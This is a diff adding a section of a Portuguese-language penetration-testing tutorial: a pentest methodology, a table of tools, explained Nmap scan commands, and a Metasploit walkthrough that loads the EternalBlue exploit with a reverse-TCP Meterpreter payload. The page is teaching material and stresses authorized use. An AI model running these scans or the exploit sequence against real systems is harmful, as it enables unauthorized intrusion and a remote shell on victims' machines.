@@ -1,0 +1,132 @@
+<div class="alert danger">
+        <strong>Somente em ambientes autorizados:</strong> as técnicas abaixo devem ser aplicadas exclusivamente em laboratórios próprios, ambientes de CTF ou mediante contrato/autorização formal por escrito (regra de engajamento). Uso não autorizado é crime.
+      </div>
+
+<div class="card">
+        <h3>8.1 Metodologia de Pentest</h3>
+        <pre data-lang="fluxo"><code>1. Planejamento -&gt; Escopo, regras, autorizacao escrita
+2. Reconhecimento -&gt; Coleta passiva e ativa de informacoes
+3. Enumeracao -&gt; Identificar servicos, usuarios, versoes
+4. Vulnerabilidade -&gt; Scan de vulnerabilidades conhecidas
+5. Exploracao -&gt; Tentar explorar falhas encontradas
+6. Pos-exploracao -&gt; Escalar privilegios, pivoting
+7. Relatorio -&gt; Documentar achados e recomendacoes</code></pre>
+      </div>
+
+<div class="card">
+        <h3>8.2 Ferramentas Essenciais</h3>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Ferramenta</th><th>Funcao</th></tr></thead>
+            <tbody>
+              <tr><td>Nmap</td><td>Scanner de portas e servicos</td></tr>
+              <tr><td>Nikto</td><td>Scanner de vulnerabilidades web</td></tr>
+              <tr><td>Burp Suite</td><td>Proxy e scanner de aplicacoes web</td></tr>
+              <tr><td>OWASP ZAP</td><td>Alternativa open-source ao Burp</td></tr>
+              <tr><td>Metasploit</td><td>Framework de exploracao</td></tr>
+              <tr><td>Wireshark</td><td>Analise de pacotes</td></tr>
+              <tr><td>John the Ripper</td><td>Quebra de hashes</td></tr>
+              <tr><td>Hashcat</td><td>Quebra de hashes (GPU)</td></tr>
+              <tr><td>Aircrack-ng</td><td>Auditoria de redes Wi-Fi</td></tr>
+              <tr><td>Sqlmap</td><td>Automacao de SQL Injection</td></tr>
+              <tr><td>Gobuster/Dirb</td><td>Enumeracao de diretorios</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+<div class="card">
+        <h3>8.3 Nmap — Comandos Essenciais</h3>
+        <pre data-lang="bash"><code class="language-bash"># Scan basico
+nmap 192.168.1.1
+
+# Scan de todas as portas
+nmap -p- 192.168.1.1
+
+# Scan com deteccao de SO e versoes
+nmap -A 192.168.1.1
+
+# Scan silencioso (SYN)
+nmap -sS 192.168.1.1
+
+# Scan UDP
+nmap -sU 192.168.1.1
+
+# Scan de rede inteira
+nmap 192.168.1.0/24
+
+# Scan com scripts NSE (vuln scan)
+nmap --script vuln 192.168.1.1
+
+# Scan rapido das top 1000 portas
+nmap -F 192.168.1.1
+
+# Output em todos formatos
+nmap -A -oA resultado 192.168.1.1</code></pre>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Flag</th><th>O que faz</th></tr></thead>
+            <tbody>
+              <tr><td><code>nmap &lt;ip&gt;</code></td><td>Scan padrão: testa as ~1000 portas TCP mais comuns usando conexão completa (3-way handshake)</td></tr>
+              <tr><td><code>-p-</code></td><td>Escaneia <strong>todas</strong> as 65535 portas TCP, em vez de só as mais comuns — mais lento, porém completo</td></tr>
+              <tr><td><code>-A</code></td><td>Ativa detecção agressiva: sistema operacional (<code>-O</code>), versão de serviços (<code>-sV</code>), scripts padrão (<code>-sC</code>) e traceroute juntos</td></tr>
+              <tr><td><code>-sS</code></td><td>Scan "SYN stealth": envia apenas o primeiro pacote do handshake TCP e nunca completa a conexão — mais discreto e mais rápido, mas requer privilégios de root/administrador</td></tr>
+              <tr><td><code>-sU</code></td><td>Escaneia portas UDP em vez de TCP (mais lento, pois UDP não confirma recebimento)</td></tr>
+              <tr><td><code>192.168.1.0/24</code></td><td>Notação CIDR: escaneia a faixa inteira de 256 endereços da sub-rede de uma vez</td></tr>
+              <tr><td><code>--script vuln</code></td><td>Roda a categoria de scripts NSE (Nmap Scripting Engine) voltada a identificar vulnerabilidades conhecidas nos serviços encontrados</td></tr>
+              <tr><td><code>-F</code></td><td>"Fast": limita o scan às 100 portas mais comuns (mais rápido que o padrão de ~1000)</td></tr>
+              <tr><td><code>-oA resultado</code></td><td>Salva a saída em três formatos simultâneos (<code>.nmap</code>, <code>.xml</code>, <code>.gnmap</code>) com o prefixo "resultado", útil para depois importar em outra ferramenta ou gerar relatório</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+<div class="card">
+        <h3>8.4 Metasploit — Conceitos</h3>
+        <pre data-lang="bash"><code class="language-bash"># Iniciar Metasploit
+msfconsole
+
+# Buscar exploit
+search ms17-010
+
+# Usar exploit
+use exploit/windows/smb/ms17_010_eternalblue
+
+# Ver opcoes
+show options
+
+# Configurar alvo
+set RHOSTS 192.168.1.10
+
+# Ver payloads disponiveis
+show payloads
+
+# Selecionar payload
+set payload windows/x64/meterpreter/reverse_tcp
+
+# Configurar IP local
+set LHOST 192.168.1.5
+
+# Executar
+exploit</code></pre>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Comando</th><th>O que faz</th></tr></thead>
+            <tbody>
+              <tr><td><code>msfconsole</code></td><td>Abre o console interativo do Metasploit Framework, onde todos os comandos seguintes são digitados</td></tr>
+              <tr><td><code>search ms17-010</code></td><td>Busca no banco de módulos do Metasploit por exploits, scanners ou payloads relacionados ao termo (aqui, a vulnerabilidade EternalBlue)</td></tr>
+              <tr><td><code>use &lt;caminho/do/exploit&gt;</code></td><td>Carrega um módulo específico como o módulo ativo da sessão atual, habilitando seus comandos e opções</td></tr>
+              <tr><td><code>show options</code></td><td>Lista todos os parâmetros configuráveis do módulo carregado (obrigatórios e opcionais) e seus valores atuais</td></tr>
+              <tr><td><code>set RHOSTS &lt;ip&gt;</code></td><td>Define o(s) host(s) alvo (Remote Host) que o exploit vai atacar</td></tr>
+              <tr><td><code>show payloads</code></td><td>Lista os payloads compatíveis com o exploit selecionado — o payload é o código que roda na máquina alvo após a exploração bem-sucedida</td></tr>
+              <tr><td><code>set payload &lt;caminho&gt;</code></td><td>Define qual payload será entregue (aqui, um Meterpreter reverso para Windows 64-bit)</td></tr>
+              <tr><td><code>set LHOST &lt;ip&gt;</code></td><td>Define o IP local (Local Host, sua máquina atacante) para onde a conexão reversa do payload vai se conectar</td></tr>
+              <tr><td><code>exploit</code></td><td>Executa o módulo carregado com as opções configuradas, tentando efetivamente comprometer o alvo</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+<div class="alert gold">
+        <strong>Pratique de forma autorizada:</strong> plataformas como TryHackMe e Hack The Box oferecem máquinas vulneráveis criadas propositalmente para treino legal de pentest.
+      </div>
